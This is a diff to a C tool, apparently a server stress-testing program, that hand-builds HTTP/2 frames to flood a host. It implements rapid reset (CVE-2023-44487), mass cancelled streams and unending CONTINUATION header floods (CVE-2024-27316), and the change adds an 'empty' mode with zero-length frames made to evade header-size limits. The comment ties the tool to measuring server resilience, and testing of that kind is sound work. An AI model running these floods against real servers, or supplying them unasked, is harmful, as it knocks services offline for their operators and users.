@@ -1,13 +1,14 @@
 /* What a client of HTTP/2 does to keep a server busy for nothing (choice 4636), for as long as it is told, while others
    ask the same server at a steady rate (`oha`). No library of HTTP/2 will do it, so the frames are written here.
 
-       floods HOST:PORT resets|begun|heads [options]
+       floods HOST:PORT resets|begun|heads|empty [options]
 
    resets   a request, and at once the frame that takes it back, over and over ("rapid reset", CVE-2023-44487). To the client
             none of them is open, so no limit on requests at once ever holds it; the server has begun on each
    begun    100 requests at once, each taken back when its answer begins, and another in its place
    heads    a request whose headers never end: CONTINUATION frames of 16 KB full of them, the last one never sent
             (CVE-2024-27316 and its like). What a server keeps of them is memory
+   empty    the same with frames that hold nothing, so that a limit on the size of the headers is never reached
 
    Options:
      --conns N        connections (10)
@@ -47,8 +48,8 @@ static const char* const CODES[MOST_CODES] = {"NO_ERROR", "PROTOCOL_ERROR", "INT
                                               "STREAM_CLOSED", "FRAME_SIZE_ERROR", "REFUSED_STREAM", "CANCEL", "COMPRESSION_ERROR",
                                               "CONNECT_ERROR", "ENHANCE_YOUR_CALM", "INADEQUATE_SECURITY", "HTTP_1_1_REQUIRED"};
 
-enum { RESETS, BEGUN, HEADS };
-static const char* const KINDS[] = {"resets", "begun", "heads"};
+enum { RESETS, BEGUN, HEADS, EMPTY };
+static const char* const KINDS[] = {"resets", "begun", "heads", "empty"};
 static int kind = -1, conns_n = 10, threads_n = 1;
 static double duration = 10;
 static const char* path = "/page";
@@ -57,7 +58,7 @@ static uint8_t request[512], more[FRAME + HEADS_FRAME];
 static size_t request_size, more_size;
 
 static void usage(const char* why) {
-    fprintf(stderr, PROGRAM ": %s\nusage: floods HOST:PORT resets|begun|heads [--conns N] [--threads T] [--duration S] [--path PATH]\n", why);
+    fprintf(stderr, PROGRAM ": %s\nusage: floods HOST:PORT resets|begun|heads|empty [--conns N] [--threads T] [--duration S] [--path PATH]\n", why);
     exit(2);
 }
 
@@ -231,7 +232,7 @@ static void fill(conn* c) {
             c->requests++;
             c->frames += 2;
         }
-    } else if (kind == HEADS) {
+    } else if (kind == HEADS || kind == EMPTY) {
         if (!c->in_head) {
             c->out_n += put_request(c->out, 1, 0);
             c->in_head = true;
